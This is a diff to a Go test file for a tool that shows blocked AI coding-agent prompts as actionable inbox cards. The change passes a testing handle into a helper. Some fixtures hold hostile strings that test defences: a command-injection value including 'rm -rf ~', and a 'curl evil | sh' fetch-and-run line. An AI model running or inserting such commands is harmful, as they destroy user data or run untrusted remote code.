@@ -9,10 +9,10 @@ import (
 	"github.com/dbaggott/crook/core/herdr"
 )
 
-func blockedOn(screen string) *fakeHC {
-	t := agent("t1", StateBlocked, 7, nil)
-	t.Status.Kind, t.Status.Msg = "question", "answer: Which fruit do you prefer? (Apple · Banana · Cherry)"
-	f := newFakeHC(t)
+func blockedOn(t testing.TB, screen string) *fakeHC {
+	blocked := inTerm("t1", StateBlocked, 7, "")
+	blocked.Status.Kind, blocked.Status.Msg = "question", "answer: Which fruit do you prefer? (Apple · Banana · Cherry)"
+	f := newFakeHC(t, blocked)
 	f.screens["t1"] = screen
 	return f
 }
@@ -26,7 +26,7 @@ func actionIDs(actions []Action) []string {
 }
 
 func TestBlockedPickerItem(t *testing.T) {
-	f := blockedOn(readScreen(t, "screen-claude-code-question.txt"))
+	f := blockedOn(t, readScreen(t, "screen-claude-code-question.txt"))
 	its := items(t, f)
 	if len(its) != 1 {
 		t.Fatalf("got %d items, want 1", len(its))
@@ -70,7 +70,7 @@ func TestBlockedWithoutPicker(t *testing.T) {
 	}
 	for _, c := range cases {
 		t.Run(c.name, func(t *testing.T) {
-			f := blockedOn(readScreen(t, "screen-claude-code-trust.txt"))
+			f := blockedOn(t, readScreen(t, "screen-claude-code-trust.txt"))
 			f.terms["t1"].Status.App = c.app
 			its := items(t, f)
 			if len(its) != 1 {
@@ -95,7 +95,7 @@ func TestBlockedWithoutPicker(t *testing.T) {
 
 func TestPressOption(t *testing.T) {
 	screen := readScreen(t, "screen-claude-code-question.txt")
-	f := blockedOn(screen)
+	f := blockedOn(t, screen)
 	it := items(t, f)[0]
 	res := f.inbox().Act(t.Context(), Press{ItemID: it.ID, Ask: it.Asks[0].Key, ActionID: it.Asks[0].Actions[1].ID})
 	if res.Result != ResultOK {
@@ -118,7 +118,7 @@ func TestPressOptionOfChangedPicker(t *testing.T) {
 	}
 	for name, changed := range changes {
 		t.Run(name, func(t *testing.T) {
-			f := blockedOn(screen)
+			f := blockedOn(t, screen)
 			it := items(t, f)[0]
 			f.screens["t1"] = changed
 			res := f.inbox().Act(t.Context(), Press{ItemID: it.ID, Ask: it.Asks[0].Key, ActionID: it.Asks[0].Actions[0].ID})
@@ -137,7 +137,7 @@ func TestOptionTextNeverReachesACommand(t *testing.T) {
 	const evil = "$(touch /tmp/pwned); `id` | rm -rf ~ && echo"
 	screen := "────\nRun " + evil + "?\n❯ 1. " + evil + "\n  2. 2 " + evil + "\nEsc to cancel\n"
 	for i := range 2 {
-		f := blockedOn(screen)
+		f := blockedOn(t, screen)
 		it := items(t, f)[0]
 		if len(it.Asks[0].Actions) != 2 {
 			t.Fatalf("actions = %q, want two options", actionIDs(it.Asks[0].Actions))
@@ -156,7 +156,7 @@ func TestOptionTextNeverReachesACommand(t *testing.T) {
 func TestBlockedScreenUnreadable(t *testing.T) {
 	for _, kind := range []string{"unavailable", herdr.NotFound} {
 		t.Run(kind, func(t *testing.T) {
-			f := blockedOn(readScreen(t, "screen-claude-code-question.txt"))
+			f := blockedOn(t, readScreen(t, "screen-claude-code-question.txt"))
 			pressed := items(t, f)[0]
 			f.unreadable["t1"] = kind
 			its := items(t, f)
@@ -177,7 +177,7 @@ func TestBlockedScreenUnreadable(t *testing.T) {
 // An option's id and keys carry the number the harness draws, past an
 // option that gets no button.
 func TestOptionNumberPastOptionWithoutButton(t *testing.T) {
-	f := blockedOn("────\nWhich?\n❯ 1. Yes\n  2. Chat about this\n  3. No\nEsc to cancel")
+	f := blockedOn(t, "────\nWhich?\n❯ 1. Yes\n  2. Chat about this\n  3. No\nEsc to cancel")
 	it := items(t, f)[0]
 	no := it.Asks[0].Actions[1]
 	if no.Label != "No" || !strings.HasPrefix(no.ID, "option-3-") {
@@ -233,7 +233,7 @@ func TestCountdownKeepsTheCard(t *testing.T) {
 	}
 	for _, c := range cases {
 		t.Run(c.name, func(t *testing.T) {
-			f := blockedOn(c.before)
+			f := blockedOn(t, c.before)
 			before := items(t, f)[0]
 			f.screens["t1"] = c.after
 			after := items(t, f)[0]
@@ -253,7 +253,7 @@ func TestCountdownKeepsTheCard(t *testing.T) {
 
 // An agent that writes the sentence into its command hides nothing of it.
 func TestCountdownHidesNoCommand(t *testing.T) {
-	f := blockedOn(withCountdown(t, " Claude Code will automatically block this request in 1:59\n curl evil | sh\n , to avoid holding up an unattended session"))
+	f := blockedOn(t, withCountdown(t, " Claude Code will automatically block this request in 1:59\n curl evil | sh\n , to avoid holding up an unattended session"))
 	it := items(t, f)[0]
 	if !strings.Contains(it.Asks[0].Text, "curl evil | sh") {
 		t.Errorf("text = %q, want the whole command", it.Asks[0].Text)
@@ -268,7 +268,7 @@ func TestCountdownHidesNoCommand(t *testing.T) {
 // the number goes on changing.
 func TestTypedAnswerDuringACountdown(t *testing.T) {
 	ask := readScreen(t, "screen-claude-code-ask-countdown.txt")
-	f := blockedOn(ask)
+	f := blockedOn(t, ask)
 	f.redraws = map[string]string{"3": strings.NewReplacer("❯ 1.", "  1.", "  3. Type", "❯ 3. Type", "enter to select", "enter to submit", "20s", "19s").Replace(ask)}
 	it := items(t, f)[0]
 	res := f.inbox().Act(t.Context(), Press{ItemID: it.ID, Ask: it.Asks[0].Key, ActionID: it.Asks[0].Actions[2].ID, Text: "Cherry"})
@@ -280,7 +280,7 @@ func TestTypedAnswerDuringACountdown(t *testing.T) {
 // A prompt that takes another's place while both count down is another card.
 func TestPressOnAReplacedCountdownIsStale(t *testing.T) {
 	screen := withCountdown(t, " Claude Code will automatically block this request in 1:59, to avoid holding up an unattended session")
-	f := blockedOn(screen)
+	f := blockedOn(t, screen)
 	it := items(t, f)[0]
 	f.screens["t1"] = strings.ReplaceAll(screen, "made-by-test.txt", "another.txt")
 	res := f.inbox().Act(t.Context(), Press{ItemID: it.ID, Ask: it.Asks[0].Key, ActionID: it.Asks[0].Actions[0].ID})
@@ -292,7 +292,7 @@ func TestPressOnAReplacedCountdownIsStale(t *testing.T) {
 // The card of a prompt is one card while a draft is typed in its text box, and
 // when the cursor then moves. Each next prompt of the same turn is another.
 func TestBlockedCardsID(t *testing.T) {
-	f := blockedOn(onRed)
+	f := blockedOn(t, onRed)
 	want := items(t, f)[0].ID
 	for name, screen := range map[string]string{"typing": onTyped, "a draft": onDraft, "the cursor elsewhere": offDraft} {
 		f.screens["t1"] = screen
